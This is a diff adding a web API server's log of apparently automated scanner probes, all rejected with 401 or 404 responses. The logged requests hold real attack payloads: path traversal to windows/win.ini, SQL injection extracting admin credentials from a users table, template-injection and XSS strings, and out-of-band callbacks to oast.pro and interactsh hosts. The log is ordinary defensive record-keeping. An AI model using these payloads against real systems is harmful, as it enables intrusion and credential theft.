@@ -1,0 +1,86 @@
+2026-04-18 02:04:42 - root - INFO - Request: GET http://4.242.57.122//?url=..%2f..%2f..%2f..%2f..%2f..%2fwindows/win.ini user_id=n/a
+2026-04-18 02:04:42 - root - INFO - Request: GET http://4.242.57.122//?page=..%2f..%2f..%2f..%2f..%2fwindows/win.ini user_id=n/a
+2026-04-18 02:04:42 - app.core.auth - INFO - No X-User-Id provided for GET //; user_id will be None
+2026-04-18 02:04:42 - app.core.auth - WARNING - API key missing for GET // user_id=None
+2026-04-18 02:04:42 - app.core.auth - INFO - No X-User-Id provided for GET //; user_id will be None
+2026-04-18 02:04:42 - app.core.auth - WARNING - API key missing for GET // user_id=None
+2026-04-18 02:04:42 - root - INFO - Response: 401 user_id=n/a processing_time=0.0076s
+2026-04-18 02:04:42 - root - INFO - Response: 401 user_id=n/a processing_time=0.0068s
+2026-04-18 02:04:42 - root - INFO - Request: GET http://4.242.57.122//?redirect=..%2f..%2f..%2f..%2fwindows/win.ini user_id=n/a
+2026-04-18 02:04:42 - app.core.auth - INFO - No X-User-Id provided for GET //; user_id will be None
+2026-04-18 02:04:42 - app.core.auth - WARNING - API key missing for GET // user_id=None
+2026-04-18 02:04:42 - root - INFO - Response: 401 user_id=n/a processing_time=0.0009s
+2026-04-18 19:12:40 - root - INFO - Request: POST http://4.242.57.122/ws/v1/cluster/apps/new-application user_id=n/a
+2026-04-18 19:12:40 - app.core.auth - INFO - No X-User-Id provided for POST /ws/v1/cluster/apps/new-application; user_id will be None
+2026-04-18 19:12:40 - app.core.auth - WARNING - API key missing for POST /ws/v1/cluster/apps/new-application user_id=None
+2026-04-18 19:12:40 - root - INFO - Response: 401 user_id=n/a processing_time=0.0010s
+2026-04-18 19:12:48 - root - INFO - Request: GET http://4.242.57.122/actuator/prometheus;/../../ user_id=n/a
+2026-04-18 19:12:48 - app.core.auth - INFO - No X-User-Id provided for GET /actuator/prometheus;/../../; user_id will be None
+2026-04-18 19:12:48 - app.core.auth - WARNING - API key missing for GET /actuator/prometheus;/../../ user_id=None
+2026-04-18 19:12:48 - root - INFO - Response: 401 user_id=n/a processing_time=0.0010s
+2026-04-18 22:04:34 - root - INFO - Request: POST http://4.242.57.122/ws/rest/v1/xxxxxx user_id=n/a
+2026-04-18 22:04:34 - app.core.auth - INFO - No X-User-Id provided for POST /ws/rest/v1/xxxxxx; user_id will be None
+2026-04-18 22:04:34 - app.core.auth - WARNING - API key missing for POST /ws/rest/v1/xxxxxx user_id=None
+2026-04-18 22:04:34 - root - INFO - Response: 401 user_id=n/a processing_time=0.0008s
+2026-04-18 22:08:17 - root - INFO - Request: POST http://4.242.57.122/ws/km-wsdl/setting/address_book user_id=n/a
+2026-04-18 22:08:17 - app.core.auth - INFO - No X-User-Id provided for POST /ws/km-wsdl/setting/address_book; user_id will be None
+2026-04-18 22:08:17 - app.core.auth - WARNING - API key missing for POST /ws/km-wsdl/setting/address_book user_id=None
+2026-04-18 22:08:17 - root - INFO - Response: 401 user_id=n/a processing_time=0.0009s
+2026-04-18 22:10:38 - root - INFO - Request: GET http://4.242.57.122/ws/msw/tenant/' union select (select ID from SGMSDB.DOMAINS limit 1), '', '', '', '', '', (select concat(id, ':', password) from sgmsdb.users where active = '1' order by issuperadmin desc limit 1 offset 0),'', '', ' user_id=n/a
+2026-04-18 22:10:38 - app.core.auth - INFO - No X-User-Id provided for GET /ws/msw/tenant/' union select (select ID from SGMSDB.DOMAINS limit 1), '', '', '', '', '', (select concat(id, ':', password) from sgmsdb.users where active = '1' order by issuperadmin desc limit 1 offset 0),'', '', '; user_id will be None
+2026-04-18 22:10:38 - app.core.auth - WARNING - API key missing for GET /ws/msw/tenant/' union select (select ID from SGMSDB.DOMAINS limit 1), '', '', '', '', '', (select concat(id, ':', password) from sgmsdb.users where active = '1' order by issuperadmin desc limit 1 offset 0),'', '', ' user_id=None
+2026-04-18 22:10:38 - root - INFO - Response: 401 user_id=n/a processing_time=0.0009s
+2026-04-18 22:10:39 - root - INFO - Request: GET http://4.242.57.122/ws/msw/tenant/' union select (select ID from SGMSDB.DOMAINS), '', '', '', '', '', (select MD5(999999999)),'', '', ' user_id=n/a
+2026-04-18 22:10:39 - app.core.auth - INFO - No X-User-Id provided for GET /ws/msw/tenant/' union select (select ID from SGMSDB.DOMAINS), '', '', '', '', '', (select MD5(999999999)),'', '', '; user_id will be None
+2026-04-18 22:10:39 - app.core.auth - WARNING - API key missing for GET /ws/msw/tenant/' union select (select ID from SGMSDB.DOMAINS), '', '', '', '', '', (select MD5(999999999)),'', '', ' user_id=None
+2026-04-18 22:10:39 - root - INFO - Response: 401 user_id=n/a processing_time=0.0012s
+2026-04-18 22:13:37 - root - INFO - Request: GET http://4.242.57.122/// user_id=n/a
+2026-04-18 22:13:37 - app.core.auth - INFO - No X-User-Id provided for GET ///; user_id will be None
+2026-04-18 22:13:37 - app.core.auth - WARNING - API key missing for GET /// user_id=None
+2026-04-18 22:13:37 - root - INFO - Response: 401 user_id=n/a processing_time=0.0009s
+2026-04-18 22:15:05 - root - INFO - Request: GET http://4.242.57.122/public/../\oast.pro/?/../.. user_id=n/a
+2026-04-18 22:15:05 - app.core.auth - INFO - No X-User-Id provided for GET /public/../\oast.pro/; user_id will be None
+2026-04-18 22:15:05 - app.core.auth - WARNING - API key missing for GET /public/../\oast.pro/ user_id=None
+2026-04-18 22:15:05 - root - INFO - Response: 401 user_id=n/a processing_time=0.0010s
+2026-04-18 22:15:20 - root - INFO - Request: GET http://4.242.57.122/docs/1.0/?{{phpinfo()}} user_id=n/a
+2026-04-18 22:15:20 - root - INFO - Response: 404 user_id=n/a processing_time=0.0020s
+2026-04-18 22:15:59 - root - INFO - Request: GET http://4.242.57.122//?page_id=2&cfsPreFill=1&first_name=%7B%7B43788*43519%7D%7D user_id=n/a
+2026-04-18 22:15:59 - app.core.auth - INFO - No X-User-Id provided for GET //; user_id will be None
+2026-04-18 22:15:59 - app.core.auth - WARNING - API key missing for GET // user_id=None
+2026-04-18 22:15:59 - root - INFO - Response: 401 user_id=n/a processing_time=0.0009s
+2026-04-18 22:16:00 - root - INFO - Request: GET http://4.242.57.122//?page_id=3&cfsPreFill=1&first_name=%7B%7B43788*43519%7D%7D user_id=n/a
+2026-04-18 22:16:00 - app.core.auth - INFO - No X-User-Id provided for GET //; user_id will be None
+2026-04-18 22:16:00 - app.core.auth - WARNING - API key missing for GET // user_id=None
+2026-04-18 22:16:00 - root - INFO - Response: 401 user_id=n/a processing_time=0.0010s
+2026-04-18 22:16:00 - root - INFO - Request: GET http://4.242.57.122//?page_id=4&cfsPreFill=1&first_name=%7B%7B43788*43519%7D%7D user_id=n/a
+2026-04-18 22:16:00 - app.core.auth - INFO - No X-User-Id provided for GET //; user_id will be None
+2026-04-18 22:16:00 - app.core.auth - WARNING - API key missing for GET // user_id=None
+2026-04-18 22:16:00 - root - INFO - Response: 401 user_id=n/a processing_time=0.0008s
+2026-04-18 22:16:00 - root - INFO - Request: GET http://4.242.57.122//?page_id=5&cfsPreFill=1&first_name=%7B%7B43788*43519%7D%7D user_id=n/a
+2026-04-18 22:16:00 - app.core.auth - INFO - No X-User-Id provided for GET //; user_id will be None
+2026-04-18 22:16:00 - app.core.auth - WARNING - API key missing for GET // user_id=None
+2026-04-18 22:16:00 - root - INFO - Response: 401 user_id=n/a processing_time=0.0008s
+2026-04-18 22:16:01 - root - INFO - Request: GET http://4.242.57.122//?page_id=6&cfsPreFill=1&first_name=%7B%7B43788*43519%7D%7D user_id=n/a
+2026-04-18 22:16:01 - app.core.auth - INFO - No X-User-Id provided for GET //; user_id will be None
+2026-04-18 22:16:01 - app.core.auth - WARNING - API key missing for GET // user_id=None
+2026-04-18 22:16:01 - root - INFO - Response: 401 user_id=n/a processing_time=0.0009s
+2026-04-18 22:17:57 - root - INFO - Request: GET http://4.242.57.122//interact.sh//.. user_id=n/a
+2026-04-18 22:17:57 - app.core.auth - INFO - No X-User-Id provided for GET //interact.sh//..; user_id will be None
+2026-04-18 22:17:57 - app.core.auth - WARNING - API key missing for GET //interact.sh//.. user_id=None
+2026-04-18 22:17:57 - root - INFO - Response: 401 user_id=n/a processing_time=0.0007s
+2026-04-18 22:19:41 - root - INFO - Request: GET http://4.242.57.122/\oast.pro//.. user_id=n/a
+2026-04-18 22:19:41 - app.core.auth - INFO - No X-User-Id provided for GET /\oast.pro//..; user_id will be None
+2026-04-18 22:19:41 - app.core.auth - WARNING - API key missing for GET /\oast.pro//.. user_id=None
+2026-04-18 22:19:41 - root - INFO - Response: 401 user_id=n/a processing_time=0.0010s
+2026-04-18 22:20:47 - root - INFO - Request: GET http://4.242.57.122/<style onload=alert`document.domain`;>../../ user_id=n/a
+2026-04-18 22:20:47 - app.core.auth - INFO - No X-User-Id provided for GET /<style onload=alert`document.domain`;>../../; user_id will be None
+2026-04-18 22:20:47 - app.core.auth - WARNING - API key missing for GET /<style onload=alert`document.domain`;>../../ user_id=None
+2026-04-18 22:20:47 - root - INFO - Response: 401 user_id=n/a processing_time=0.0009s
+2026-04-18 22:20:57 - root - INFO - Request: GET http://4.242.57.122//interactsh.com/.. user_id=n/a
+2026-04-18 22:20:57 - app.core.auth - INFO - No X-User-Id provided for GET //interactsh.com/..; user_id will be None
+2026-04-18 22:20:57 - app.core.auth - WARNING - API key missing for GET //interactsh.com/.. user_id=None
+2026-04-18 22:20:57 - root - INFO - Response: 401 user_id=n/a processing_time=0.0009s
+2026-04-18 22:21:57 - root - INFO - Request: GET http://4.242.57.122/// user_id=n/a
+2026-04-18 22:21:57 - app.core.auth - INFO - No X-User-Id provided for GET ///; user_id will be None
+2026-04-18 22:21:57 - app.core.auth - WARNING - API key missing for GET /// user_id=None
+2026-04-18 22:21:57 - root - INFO - Response: 401 user_id=n/a processing_time=0.0010s
